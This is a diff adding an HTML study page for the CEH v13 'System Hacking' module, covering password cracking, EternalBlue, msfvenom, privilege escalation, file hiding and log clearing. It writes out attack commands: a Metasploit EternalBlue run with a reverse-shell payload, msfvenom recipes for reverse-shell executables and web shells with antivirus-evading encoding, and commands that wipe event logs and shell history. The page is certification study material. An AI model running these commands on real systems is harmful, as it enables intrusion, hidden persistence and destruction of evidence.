@@ -1,0 +1,758 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>CEH v13 | Module 06: System Hacking</title>
+
+<link href="https://fonts.googleapis.com/css2?family=Orbitron:wght@500;700;900&family=Poppins:wght@400;600;700;800&display=swap" rel="stylesheet">
+
+<style>
+:root {
+  --bg-dark: #030303;
+  --green: #00ff66;
+  --green-glow: rgba(0, 255, 102, 0.45);
+  --red: #ff2e2e;
+  --red-glow: rgba(255, 46, 46, 0.5);
+  --card-bg: rgba(14, 14, 20, 0.96);
+  --card-border: rgba(0, 255, 102, 0.35);
+  --text-main: #ffffff;
+  --text-muted: #d0d0d0;
+}
+
+*{
+  margin: 0;
+  padding: 0;
+  box-sizing: border-box;
+  scroll-behavior: smooth;
+}
+
+body {
+  background: var(--bg-dark);
+  font-family: 'Poppins', sans-serif;
+  color: var(--text-main);
+  overflow-x: hidden;
+  position: relative;
+}
+
+canvas {
+  position: fixed;
+  top: 0;
+  left: 0;
+  z-index: -2;
+}
+
+.overlay {
+  position: fixed;
+  width: 100%;
+  height: 100%;
+  background: radial-gradient(circle at center, rgba(5, 5, 5, 0.75) 0%, rgba(2, 2, 2, 0.98) 100%);
+  z-index: -1;
+  pointer-events: none;
+}
+
+/* --- NAVIGATION BAR --- */
+nav {
+  display: flex;
+  justify-content: space-between;
+  align-items: center;
+  padding: 16px 4%;
+  position: fixed;
+  top: 0;
+  width: 100%;
+  background: rgba(5, 5, 5, 0.96);
+  backdrop-filter: blur(12px);
+  border-bottom: 2px solid var(--green);
+  z-index: 999;
+}
+
+nav h2 {
+  font-family: 'Orbitron', sans-serif;
+  color: var(--green);
+  font-size: 22px;
+  letter-spacing: 2px;
+  text-shadow: 0 0 12px var(--green-glow);
+}
+
+nav ul {
+  display: flex;
+  gap: 12px;
+  list-style: none;
+}
+
+nav a {
+  color: #fff;
+  text-decoration: none;
+  font-size: 13px;
+  font-weight: 600;
+  padding: 6px 10px;
+  border-radius: 4px;
+  transition: all 0.3s ease;
+  border: 1px solid transparent;
+}
+
+nav a:hover {
+  color: var(--green);
+  border-color: var(--green);
+  background: rgba(0, 255, 102, 0.1);
+  box-shadow: 0 0 10px var(--green-glow);
+}
+
+/* --- HERO PRESENTATION HEADER --- */
+.hero {
+  min-height: 55vh;
+  display: flex;
+  justify-content: center;
+  align-items: center;
+  flex-direction: column;
+  text-align: center;
+  padding: 120px 20px 30px;
+}
+
+.mod-badge {
+  font-family: 'Orbitron', sans-serif;
+  font-size: 15px;
+  color: var(--red);
+  background: rgba(255, 46, 46, 0.15);
+  border: 2px solid var(--red);
+  padding: 8px 24px;
+  border-radius: 30px;
+  letter-spacing: 3px;
+  margin-bottom: 18px;
+  font-weight: 700;
+  box-shadow: 0 0 15px var(--red-glow);
+}
+
+.hero h1 {
+  font-size: clamp(38px, 5.5vw, 68px);
+  font-family: 'Orbitron', sans-serif;
+  color: var(--green);
+  text-shadow: 0 0 30px var(--green-glow);
+  letter-spacing: 2px;
+  line-height: 1.25;
+}
+
+.hero p {
+  max-width: 900px;
+  margin-top: 20px;
+  font-size: 19px;
+  line-height: 1.8;
+  color: #ffffff;
+  background: rgba(14, 14, 20, 0.92);
+  padding: 22px 30px;
+  border-radius: 14px;
+  border: 2px solid var(--card-border);
+  box-shadow: 0 0 25px rgba(0, 255, 102, 0.15);
+}
+
+/* --- SECTIONS & TITLES --- */
+section {
+  padding: 70px 5%;
+}
+
+.section-title {
+  font-size: clamp(26px, 3.5vw, 40px);
+  font-family: 'Orbitron', sans-serif;
+  color: var(--green);
+  margin-bottom: 45px;
+  text-align: center;
+  position: relative;
+  letter-spacing: 1px;
+  text-shadow: 0 0 15px var(--green-glow);
+}
+
+.section-title::after {
+  content: '';
+  position: absolute;
+  bottom: -14px;
+  left: 50%;
+  transform: translateX(-50%);
+  width: 90px;
+  height: 4px;
+  background: var(--red);
+  box-shadow: 0 0 12px var(--red);
+}
+
+.grid {
+  display: grid;
+  grid-template-columns: repeat(auto-fit, minmax(310px, 1fr));
+  gap: 25px;
+}
+
+/* --- CARDS & HOVER ANIMATIONS --- */
+.card {
+  background: var(--card-bg);
+  padding: 28px;
+  border-radius: 14px;
+  border-left: 5px solid var(--green);
+  border-top: 1px solid var(--card-border);
+  border-right: 1px solid var(--card-border);
+  border-bottom: 1px solid var(--card-border);
+  transition: all 0.4s cubic-bezier(0.175, 0.885, 0.32, 1.275);
+  cursor: pointer;
+  position: relative;
+}
+
+.card.red-card {
+  border-left-color: var(--red);
+}
+
+.card:hover {
+  transform: translateY(-8px) scale(1.02);
+  box-shadow: 0 15px 35px var(--green-glow);
+  border-color: var(--green);
+}
+
+.card.red-card:hover {
+  box-shadow: 0 15px 35px var(--red-glow);
+  border-color: var(--red);
+}
+
+.card h3 {
+  color: var(--green);
+  font-size: 20px;
+  margin-bottom: 12px;
+  font-family: 'Orbitron', sans-serif;
+}
+
+.card.red-card h3 {
+  color: var(--red);
+}
+
+.card p, .card ul {
+  color: var(--text-muted);
+  font-size: 15px;
+  line-height: 1.7;
+}
+
+.card ul {
+  margin-left: 18px;
+  margin-top: 8px;
+}
+
+.click-hint {
+  display: block;
+  margin-top: 16px;
+  font-size: 11px;
+  color: var(--green);
+  font-family: 'Orbitron', sans-serif;
+  letter-spacing: 1px;
+  text-transform: uppercase;
+  font-weight: 700;
+}
+
+/* --- CODE COMMAND BOX --- */
+code.cmd {
+  background: #111;
+  color: var(--green);
+  padding: 5px 10px;
+  border-radius: 4px;
+  font-family: monospace;
+  border: 1px solid rgba(0, 255, 102, 0.3);
+  display: block;
+  margin-top: 6px;
+  word-break: break-all;
+  font-size: 14px;
+}
+
+/* --- HIGH VISIBILITY TABLES --- */
+.table-container {
+  overflow-x: auto;
+  margin-top: 25px;
+  border-radius: 14px;
+  border: 2px solid var(--card-border);
+  box-shadow: 0 10px 30px rgba(0,0,0,0.8);
+}
+
+table {
+  width: 100%;
+  border-collapse: collapse;
+  background: var(--card-bg);
+  text-align: left;
+}
+
+th, td {
+  padding: 16px 20px;
+  border-bottom: 1px solid rgba(255, 255, 255, 0.1);
+  font-size: 15px;
+}
+
+th {
+  background: rgba(0, 255, 102, 0.15);
+  color: var(--green);
+  font-family: 'Orbitron', sans-serif;
+  font-size: 16px;
+  letter-spacing: 1px;
+}
+
+tr:hover {
+  background: rgba(0, 255, 102, 0.08);
+  cursor: pointer;
+}
+
+/* --- DIAGRAM CONTAINERS --- */
+.diagram-box {
+  background: rgba(10, 10, 15, 0.95);
+  border: 2px solid var(--green);
+  border-radius: 16px;
+  padding: 30px;
+  margin-top: 25px;
+  text-align: center;
+  box-shadow: 0 0 25px rgba(0, 255, 102, 0.2);
+  transition: transform 0.3s ease;
+  cursor: pointer;
+}
+
+.diagram-box:hover {
+  transform: scale(1.01);
+  box-shadow: 0 0 35px var(--green-glow);
+}
+
+/* --- MODAL POPUP FOCUS SYSTEM --- */
+.modal-backdrop {
+  position: fixed;
+  top: 0;
+  left: 0;
+  width: 100vw;
+  height: 100vh;
+  background: rgba(0, 0, 0, 0.94);
+  backdrop-filter: blur(16px);
+  z-index: 2000;
+  display: flex;
+  justify-content: center;
+  align-items: center;
+  opacity: 0;
+  pointer-events: none;
+  transition: opacity 0.4s ease;
+  padding: 25px;
+}
+
+.modal-backdrop.active {
+  opacity: 1;
+  pointer-events: all;
+}
+
+.modal-content {
+  background: #0a0a0f;
+  border: 3px solid var(--green);
+  box-shadow: 0 0 60px var(--green-glow);
+  border-radius: 18px;
+  padding: 40px;
+  max-width: 750px;
+  width: 100%;
+  transform: scale(0.7) translateY(50px);
+  transition: transform 0.4s cubic-bezier(0.175, 0.885, 0.32, 1.275);
+  position: relative;
+  color: #fff;
+}
+
+.modal-backdrop.active .modal-content {
+  transform: scale(1) translateY(0);
+}
+
+.modal-close {
+  position: absolute;
+  top: 18px;
+  right: 22px;
+  font-size: 32px;
+  color: #fff;
+  cursor: pointer;
+  transition: color 0.3s;
+}
+
+.modal-close:hover {
+  color: var(--red);
+}
+
+.modal-title {
+  font-size: 28px;
+  font-family: 'Orbitron', sans-serif;
+  color: var(--green);
+  margin-bottom: 18px;
+  text-shadow: 0 0 15px var(--green-glow);
+}
+
+.modal-body {
+  font-size: 17px;
+  line-height: 1.8;
+  color: #e0e0e0;
+  margin-bottom: 25px;
+}
+
+.modal-btn {
+  padding: 12px 30px;
+  background: var(--green);
+  color: #000;
+  font-family: 'Orbitron', sans-serif;
+  font-size: 15px;
+  font-weight: 900;
+  border: none;
+  border-radius: 6px;
+  cursor: pointer;
+  transition: all 0.3s ease;
+}
+
+.modal-btn:hover {
+  background: #fff;
+  box-shadow: 0 0 25px var(--green);
+}
+
+/* --- FOOTER --- */
+footer {
+  text-align: center;
+  padding: 35px 20px;
+  background: #020202;
+  border-top: 2px solid var(--green);
+  color: #888;
+  font-size: 14px;
+}
+
+footer span {
+  color: var(--green);
+  font-weight: 700;
+}
+
+@media (max-width: 768px) {
+  section { padding: 45px 3%; }
+  nav ul { display: none; }
+}
+</style>
+</head>
+
+<body>
+
+<canvas id="matrix"></canvas>
+<div class="overlay"></div>
+
+<!-- NAVIGATION BAR -->
+<nav>
+  <h2>MODULE 06</h2>
+  <ul>
+    <li><a href="#overview">Overview</a></li>
+    <li><a href="#passwords">Password Cracking</a></li>
+    <li><a href="#eternalblue">EternalBlue</a></li>
+    <li><a href="#msfvenom">Msfvenom</a></li>
+    <li><a href="#privilege">PrivEsc</a></li>
+    <li><a href="#hiding">Hiding Files</a></li>
+    <li><a href="#clearing">Clearing Tracks</a></li>
+  </ul>
+</nav>
+
+<!-- HERO PRESENTATION HEADER -->
+<section class="hero" id="overview">
+  <div class="mod-badge">CEH v13 Official Curriculum</div>
+  <h1>Module 06: System Hacking</h1>
+  <p>
+    Mastering the core phase of offensive security: Password Cracking, Exploitation, EternalBlue (MS17-010), Custom Payload Generation with Msfvenom, Privilege Escalation, Steganography, and Clearing Tracks.
+  </p>
+</section>
+
+<!-- SYSTEM HACKING GOALS & PHASES -->
+<section>
+  <h2 class="section-title">System Hacking Goals & Methodology</h2>
+
+  <div class="grid">
+    <div class="card" onclick="openModal('System Hacking Objectives', 'Core Goals of System Hacking:\n1. Gaining Access: Bypassing authentication or exploiting vulnerabilities to establish initial foothold.\n2. Escalating Privileges: Elevating user rights from low-privileged user to SYSTEM / Administrator / root.\n3. Maintaining Access: Establishing backdoors, trojans, or persistence mechanisms.\n4. Clearing Tracks: Erasing Event Viewer logs, bash histories, and temporary files to evade SOC detection.')">
+      <h3>System Hacking Objectives</h3>
+      <p>Transitioning from reconnaissance to active system compromise, access elevation, persistence, and trace removal.</p>
+      <ul>
+        <li>1. Gaining Access</li>
+        <li>2. Escalating Privileges</li>
+        <li>3. Maintaining Access</li>
+        <li>4. Clearing Tracks</li>
+      </ul>
+      <span class="click-hint">Click to expand details ➔</span>
+    </div>
+
+    <div class="card red-card" onclick="openModal('CeH Hacking Lifecycle', 'System Hacking Lifecycle Flow:\n\nInitial Compromise ➔ Credential Theft / Exploitation ➔ Meterpreter Session ➔ Local Privilege Escalation ➔ Dumping Hashes (NTLM / Shadow) ➔ Lateral Movement ➔ Log Wiping')">
+      <h3>System Hacking Attack Lifecycle</h3>
+      <p>Initial Compromise ➔ Session Shell ➔ Privilege Escalation ➔ Dumping Hashes ➔ Persistence ➔ Log Wiping.</p>
+      <span class="click-hint">Click to expand details ➔</span>
+    </div>
+  </div>
+</section>
+
+<!-- PASSWORD CRACKING TECHNIQUES & HASHES -->
+<section id="passwords">
+  <h2 class="section-title">Password Cracking & Hashes</h2>
+
+  <div class="grid" style="margin-bottom:25px;">
+    <div class="card" onclick="openModal('Password Cracking Categories', 'Attack Types:\n• Non-Electronic Attacks: Shoulder surfing, Dumpster diving, Social Engineering.\n• Active Online Attacks: Dictionary attacks, Brute-force, Password Spraying, Hash Injection.\n• Passive Online Attacks: Wire sniffing, Man-in-the-Middle (MitM), Replay attacks.\n• Offline Attacks: Extracting SAM database / /etc/shadow file and cracking offline via GPU (Hashcat, John the Ripper).')">
+      <h3>Attack Classifications</h3>
+      <p>• <strong>Active Online:</strong> Hydra, Medusa (Brute-force/Spraying)</p>
+      <p>• <strong>Passive Online:</strong> Sniffing hashes over wire</p>
+      <p>• <strong>Offline Attacks:</strong> Hashcat, John the Ripper on extracted SAM / Shadow files</p>
+      <span class="click-hint">Click to expand details ➔</span>
+    </div>
+
+    <div class="card red-card" onclick="openModal('Windows & Linux Hash Structures', 'Windows Hashes:\n• NTLM (NT LAN Manager): Stored in C:\\Windows\\System32\\config\\SAM or LSASS memory.\n• Structure: MD4 hash of UTF-16LE password string.\n\nLinux Hashes:\n• Stored in /etc/shadow file.\n• Format: $id$salt$hashed\n• $1$ = MD5 | $5$ = SHA-256 | $6$ = SHA-512 | $y$ = yescrypt')">
+      <h3>Windows NTLM vs Linux Shadow</h3>
+      <p><strong>Windows SAM / LSASS:</strong> Stores NTLM hashes (<code style="color:var(--green)">MD4 format</code>).</p>
+      <p><strong>Linux /etc/shadow:</strong> Stores salted hashes (<code style="color:var(--green)">$6$ = SHA-512</code>).</p>
+      <span class="click-hint">Click to expand details ➔</span>
+    </div>
+  </div>
+
+  <div class="table-container" onclick="openModal('Password Cracking Commands', 'John the Ripper Commands:\n• Unshadow: unshadow /etc/passwd /etc/shadow > unshadowed.txt\n• Crack Linux: john --wordlist=/usr/share/wordlists/rockyou.txt unshadowed.txt\n• Crack NTLM: john --format=NT SAM_hashes.txt\n\nHashcat Commands:\n• NTLM Cracking (Mode 1000): hashcat -m 1000 -a 0 hashes.txt rockyou.txt\n• SHA-512 Linux (Mode 1800): hashcat -m 1800 -a 0 shadow_hashes.txt rockyou.txt')">
+    <table>
+      <thead>
+        <tr>
+          <th>Tool</th>
+          <th>Target Hash Type</th>
+          <th>Command Syntax</th>
+        </tr>
+      </thead>
+      <tbody>
+        <tr><td>John the Ripper</td><td>Linux Unshadowed</td><td><code class="cmd">john --wordlist=/usr/share/wordlists/rockyou.txt unshadow.txt</code></td></tr>
+        <tr><td>John the Ripper</td><td>Windows NTLM SAM</td><td><code class="cmd">john --format=NT sam_hashes.txt --wordlist=rockyou.txt</code></td></tr>
+        <tr><td>Hashcat</td><td>Windows NTLM (m 1000)</td><td><code class="cmd">hashcat -m 1000 -a 0 hashes.txt /usr/share/wordlists/rockyou.txt</code></td></tr>
+        <tr><td>Hashcat</td><td>Linux SHA-512 (m 1800)</td><td><code class="cmd">hashcat -m 1800 -a 0 shadow.txt /usr/share/wordlists/rockyou.txt</code></td></tr>
+      </tbody>
+    </table>
+  </div>
+</section>
+
+<!-- ETERNALBLUE DEEP DIVE (CVE-2017-0144 / MS17-010) -->
+<section id="eternalblue">
+  <h2 class="section-title">EternalBlue Exploitation (MS17-010)</h2>
+
+  <div class="diagram-box" onclick="openModal('EternalBlue Deep Dive', 'CVE Number: CVE-2017-0144\nMicrosoft Security Bulletin: MS17-010\nCVSS v3.0 Score: 9.8 (CRITICAL)\n\nOverview:\nDeveloped by the NSA and leaked by Shadow Brokers in 2017. Targets a buffer overflow vulnerability in Microsoft SMBv1 (Server Message Block v1) protocol over TCP Port 445.\n\nImpact:\nAllows unauthenticated remote code execution (RCE) with SYSTEM level privileges. Triggered global ransomware outbreaks including WannaCry, NotPetya, and BadRabbit.')">
+    <h3 style="font-family: Orbitron; color: var(--red); font-size: 24px;">CVE-2017-0144 / MS17-010 Breakdown</h3>
+    <p style="color: var(--text-muted); max-width: 800px; margin: 12px auto; font-size: 16px;">
+      Critical remote code execution vulnerability in SMBv1 (<span style="color:var(--green)">Port 445</span>). CVSS Score: <span style="color:var(--red); font-weight:bold;">9.8 CRITICAL</span>. Gives instant <code style="color:var(--red)">NT AUTHORITY\SYSTEM</code> access.
+    </p>
+
+    <!-- ETERNALBLUE SVG EXPLOIT FLOW DIAGRAM -->
+    <svg viewBox="0 0 850 180" width="100%" height="auto" xmlns="http://www.w3.org/2000/svg">
+      <!-- Kali Attacker -->
+      <g class="diagram-node">
+        <rect x="30" y="40" width="180" height="100" rx="10" fill="#250808" stroke="#ff2e2e" stroke-width="2"/>
+        <text x="120" y="75" fill="#ff2e2e" font-family="Orbitron" font-size="15" font-weight="900" text-anchor="middle">KALI ATTACKER</text>
+        <text x="120" y="100" fill="#ffffff" font-family="Poppins" font-size="12" text-anchor="middle">Metasploit MS17-010</text>
+      </g>
+
+      <!-- Target Windows 7/Server 2008 -->
+      <g class="diagram-node">
+        <rect x="640" y="40" width="180" height="100" rx="10" fill="#0d1f12" stroke="#00ff66" stroke-width="2"/>
+        <text x="730" y="75" fill="#00ff66" font-family="Orbitron" font-size="15" font-weight="900" text-anchor="middle">WINDOWS TARGET</text>
+        <text x="730" y="100" fill="#ffffff" font-family="Poppins" font-size="12" text-anchor="middle">SMBv1 (Port 445)</text>
+      </g>
+
+      <!-- Connection Arrows -->
+      <path d="M 210 70 L 640 70" stroke="#ff2e2e" stroke-width="3"/>
+      <text x="425" y="60" fill="#ff2e2e" font-family="Orbitron" font-size="12" font-weight="bold" text-anchor="middle">1. SMBv1 Malformed Buffer Overflow Packet</text>
+
+      <path d="M 640 110 L 210 110" stroke="#00ff66" stroke-width="3" stroke-dasharray="5,5"/>
+      <text x="425" y="130" fill="#00ff66" font-family="Orbitron" font-size="12" font-weight="bold" text-anchor="middle">2. Reverse Shell (NT AUTHORITY\SYSTEM)</text>
+    </svg>
+  </div>
+
+  <div class="grid" style="margin-top:25px;">
+    <div class="card red-card" onclick="openModal('Metasploit EternalBlue Commands', 'Metasploit Module Execution Steps:\n\nmsfconsole\nuse exploit/windows/smb/ms17_010_eternalblue\nset RHOSTS 150.1.7.103\nset LHOST 150.1.7.101\nset PAYLOAD windows/x64/meterpreter/reverse_tcp\nexploit\n\nPost Exploitation Verification:\ngetuid -> NT AUTHORITY\\SYSTEM\nsysinfo')">
+      <h3>Metasploit EternalBlue Execution</h3>
+      <code class="cmd">msfconsole</code>
+      <code class="cmd">use exploit/windows/smb/ms17_010_eternalblue</code>
+      <code class="cmd">set RHOSTS 150.1.7.103</code>
+      <code class="cmd">set LHOST 150.1.7.101</code>
+      <code class="cmd">set PAYLOAD windows/x64/meterpreter/reverse_tcp</code>
+      <code class="cmd">exploit</code>
+      <span class="click-hint">Click to expand details ➔</span>
+    </div>
+
+    <div class="card" onclick="openModal('EternalBlue Mitigation', 'Mitigation & Defense:\n• Apply Microsoft Security Patch MS17-010.\n• Disable SMBv1 protocol in Windows Features.\n• Block TCP Port 445 at firewall perimeter.\n• Enforce SMB Signing and network segmentation.')">
+      <h3>EternalBlue Defenses</h3>
+      <ul>
+        <li>Apply Microsoft MS17-010 Security Patch</li>
+        <li>Disable SMBv1 in Windows Features</li>
+        <li>Block TCP Port 445 externally</li>
+        <li>Enable Network Level Authentication (NLA)</li>
+      </ul>
+      <span class="click-hint">Click to expand details ➔</span>
+    </div>
+  </div>
+</section>
+
+<!-- MSFVENOM PAYLOAD GENERATION CHEAT SHEET -->
+<section id="msfvenom">
+  <h2 class="section-title">Msfvenom Payload Cheat Sheet</h2>
+
+  <div class="table-container" onclick="openModal('Msfvenom Overview', 'Msfvenom is a combination of Msfpayload and Msfencode. It is used to generate custom standalone malicious payloads (executables, APKs, ASPX, PHP, ELF) and encode them to evade signature-based antivirus detection.')">
+    <table>
+      <thead>
+        <tr>
+          <th>Target OS / Platform</th>
+          <th>Output Format</th>
+          <th>Msfvenom Command Syntax</th>
+        </tr>
+      </thead>
+      <tbody>
+        <tr><td>Windows Executable (x64)</td><td>.exe</td><td><code class="cmd">msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=150.1.7.101 LPORT=4444 -f exe -o payload.exe</code></td></tr>
+        <tr><td>Windows Executable (x86)</td><td>.exe</td><td><code class="cmd">msfvenom -p windows/meterpreter/reverse_tcp LHOST=150.1.7.101 LPORT=4444 -f exe -o payload32.exe</code></td></tr>
+        <tr><td>Linux Binary (x64)</td><td>.elf</td><td><code class="cmd">msfvenom -p linux/x64/meterpreter/reverse_tcp LHOST=150.1.7.101 LPORT=4444 -f elf -o shell.elf</code></td></tr>
+        <tr><td>Android Application</td><td>.apk</td><td><code class="cmd">msfvenom -p android/meterpreter/reverse_tcp LHOST=150.1.7.101 LPORT=4444 -o app.apk</code></td></tr>
+        <tr><td>PHP Web Shell</td><td>.php</td><td><code class="cmd">msfvenom -p php/meterpreter/reverse_tcp LHOST=150.1.7.101 LPORT=4444 -f raw -o shell.php</code></td></tr>
+        <tr><td>ASPX IIS Web Shell</td><td>.aspx</td><td><code class="cmd">msfvenom -p windows/meterpreter/reverse_tcp LHOST=150.1.7.101 LPORT=4444 -f aspx -o shell.aspx</code></td></tr>
+        <tr><td>Shikata_Ga_Nai Encoder</td><td>.exe (Encoded)</td><td><code class="cmd">msfvenom -p windows/meterpreter/reverse_tcp LHOST=150.1.7.101 LPORT=4444 -e x86/shikata_ga_nai -i 5 -f exe -o encoded.exe</code></td></tr>
+      </tbody>
+    </table>
+  </div>
+</section>
+
+<!-- PRIVILEGE ESCALATION (PRIVESC) -->
+<section id="privilege">
+  <h2 class="section-title">Privilege Escalation Techniques</h2>
+
+  <div class="grid">
+    <div class="card" onclick="openModal('Windows Privilege Escalation', 'Windows PrivEsc Vectors:\n• Unquoted Service Paths: Executing malicious binaries placed in unquoted spaces.\n• DLL Hijacking: Placing malicious DLLs in application search paths.\n• AlwaysInstallElevated: Registry key allowing non-admins to install .msi binaries as SYSTEM.\n• Kernel Exploits: Local exploits targeting unpatched Windows kernel versions (e.g., JuicyPotato, PrintNightmare).\n• Token Impersonation: Stealing domain admin tokens using Incognito / Mimikatz.')">
+      <h3>Windows PrivEsc Vectors</h3>
+      <ul>
+        <li>Unquoted Service Paths</li>
+        <li>DLL Hijacking & AlwaysInstallElevated</li>
+        <li>Token Impersonation (Incognito / Mimikatz)</li>
+        <li>Potato Attacks (JuicyPotato, RoguePotato)</li>
+      </ul>
+      <span class="click-hint">Click to expand details ➔</span>
+    </div>
+
+    <div class="card red-card" onclick="openModal('Linux Privilege Escalation', 'Linux PrivEsc Vectors:\n• SUID/SGID Binaries: Binaries executing with owner permissions (find / -perm -4000 2>/dev/null).\n• Sudo Misconfigurations: Exploiting NOPASSWD rules in /etc/sudoers via GTFOBins.\n• Cron Jobs: Wildcard vulnerability or writable scheduled scripts running as root.\n• Kernel Exploits: Dirty COW (CVE-2016-5195), PONTKIT (CVE-2021-4034).')">
+      <h3>Linux PrivEsc Vectors</h3>
+      <ul>
+        <li>SUID/SGID Misconfigured Binaries</li>
+        <li>Sudo Abuses via GTFOBins (<code style="color:var(--green)">sudo -l</code>)</li>
+        <li>Writable Cron Jobs running as Root</li>
+        <li>Kernel Exploits (Dirty COW, PONTKIT)</li>
+      </ul>
+      <span class="click-hint">Click to expand details ➔</span>
+    </div>
+  </div>
+</section>
+
+<!-- MAINTAINING ACCESS & HIDING FILES (STEGANOGRAPHY / ADS) -->
+<section id="hiding">
+  <h2 class="section-title">Hiding Files & Steganography</h2>
+
+  <div class="grid">
+    <div class="card" onclick="openModal('Alternate Data Streams (ADS)', 'NTFS Alternate Data Streams (ADS) allows attackers to hide secret files/payloads inside legitimate text files without altering file size or checksum.\n\nCommand Example:\ntype payload.exe > normal.txt:secret.exe\nstart normal.txt:secret.exe')">
+      <h3>NTFS Alternate Data Streams (ADS)</h3>
+      <p>Hiding executable code inside NTFS file metadata without changing file size or modified timestamp[cite: 1].</p>
+      <code class="cmd">type payload.exe > textfile.txt:secret.exe</code>
+      <code class="cmd">start textfile.txt:secret.exe</code>
+      <span class="click-hint">Click to expand details ➔</span>
+    </div>
+
+    <div class="card red-card" onclick="openModal('Steganography Tools', 'Steganography is hiding secret messages or files inside cover media (images, audio, video) without raising suspicion.\n\nTools:\n• Steghide: Hide data in JPEG/WAV files (steghide embed -cf image.jpg -ef secret.txt)\n• Snow: Hiding ASCII text inside whitespace.\n• OpenStego: GUI steganography tool.')">
+      <h3>Steganography Tools</h3>
+      <p>Hiding secret data inside cover images or audio files without altering visual appearance[cite: 1].</p>
+      <code class="cmd">steghide embed -cf image.jpg -ef payload.txt</code>
+      <span class="click-hint">Click to expand details ➔</span>
+    </div>
+  </div>
+</section>
+
+<!-- CLEARING TRACKS & LOG WIPING -->
+<section id="clearing">
+  <h2 class="section-title">Covering Tracks & Log Wiping</h2>
+
+  <div class="grid">
+    <div class="card red-card" onclick="openModal('Windows Log Clearing', 'Windows Event Logs Location: C:\\Windows\\System32\\winevt\\Logs\\\n\nMeterpreter Commands:\n• clearev (Clears Application, System, and Security event logs instantly).\n\nPowerShell Commands:\n• Clear-EventLog -LogName Security, System, Application')">
+      <h3>Windows Log Clearing</h3>
+      <p>Wiping Event Viewer logs (<code style="color:var(--green)">Security, System, Application</code>) to prevent SOC detection[cite: 1].</p>
+      <code class="cmd">meterpreter > clearev</code>
+      <code class="cmd">Clear-EventLog -LogName Security, System</code>
+      <span class="click-hint">Click to expand details ➔</span>
+    </div>
+
+    <div class="card" onclick="openModal('Linux Log Clearing', 'Linux History & Log Clearing:\n\nCommands:\n• history -c && history -w\n• cat /dev/null > ~/.bash_history\n• export HISTSIZE=0\n• shred -u -z -n 3 /var/log/auth.log')">
+      <h3>Linux History & Log Erasure</h3>
+      <p>Clearing shell history files and system authentication logs[cite: 1].</p>
+      <code class="cmd">history -c && cat /dev/null > ~/.bash_history</code>
+      <code class="cmd">shred -u -z -n 3 /var/log/auth.log</code>
+      <span class="click-hint">Click to expand details ➔</span>
+    </div>
+  </div>
+</section>
+
+<!-- MODAL POPUP CONTAINER -->
+<div class="modal-backdrop" id="modalBackdrop" onclick="closeModalOnBackdrop(event)">
+  <div class="modal-content">
+    <span class="modal-close" onclick="closeModal()">&times;</span>
+    <h3 class="modal-title" id="modalTitle">Title</h3>
+    <div class="modal-body" id="modalBody">Description...</div>
+    <button class="modal-btn" onclick="closeModal()">Close Focus View</button>
+  </div>
+</div>
+
+<footer>
+  © 2026 <span>Hassan Minhal Raza</span> | CEH v13 Complete Module 06 Guide
+</footer>
+
+<script>
+// --- MATRIX CANVAS ANIMATION (RED & GREEN SYMBOLS) ---
+const canvas = document.getElementById("matrix");
+const ctx = canvas.getContext("2d");
+
+function resizeCanvas() {
+  canvas.height = window.innerHeight;
+  canvas.width = window.innerWidth;
+}
+resizeCanvas();
+window.addEventListener('resize', resizeCanvas);
+
+let letters = "0101010101010110010101100";
+letters = letters.split("");
+
+let fontSize = 14;
+let columns = canvas.width / fontSize;
+let drops = [];
+
+for(let x = 0; x < columns; x++) drops[x] = Math.floor(Math.random() * -100);
+
+function draw(){
+  ctx.fillStyle = "rgba(3, 3, 3, 0.08)";
+  ctx.fillRect(0, 0, canvas.width, canvas.height);
+
+  ctx.font = fontSize + "px monospace";
+
+  for(let i = 0; i < drops.length; i++){
+    let text = letters[Math.floor(Math.random() * letters.length)];
+    ctx.fillStyle = (i % 5 === 0) ? "#ff2e2e" : "#00ff66";
+    ctx.fillText(text, i * fontSize, drops[i] * fontSize);
+
+    if(drops[i] * fontSize > canvas.height && Math.random() > 0.975)
+      drops[i] = 0;
+
+    drops[i]++;
+  }
+}
+setInterval(draw, 33);
+
+// --- MODAL POPUP FOCUS LOGIC ---
+const modalBackdrop = document.getElementById('modalBackdrop');
+const modalTitle = document.getElementById('modalTitle');
+const modalBody = document.getElementById('modalBody');
+
+function openModal(title, bodyText) {
+  modalTitle.textContent = title;
+  modalBody.innerText = bodyText;
+  modalBackdrop.classList.add('active');
+  document.body.style.overflow = 'hidden';
+}
+
+function closeModal() {
+  modalBackdrop.classList.remove('active');
+  document.body.style.overflow = 'auto';
+}
+
+function closeModalOnBackdrop(e) {
+  if (e.target === modalBackdrop) {
+    closeModal();
+  }
+}
+
+document.addEventListener('keydown', (e) => {
+  if (e.key === 'Escape') closeModal();
+});
+</script>
+
+</body>
+</html>
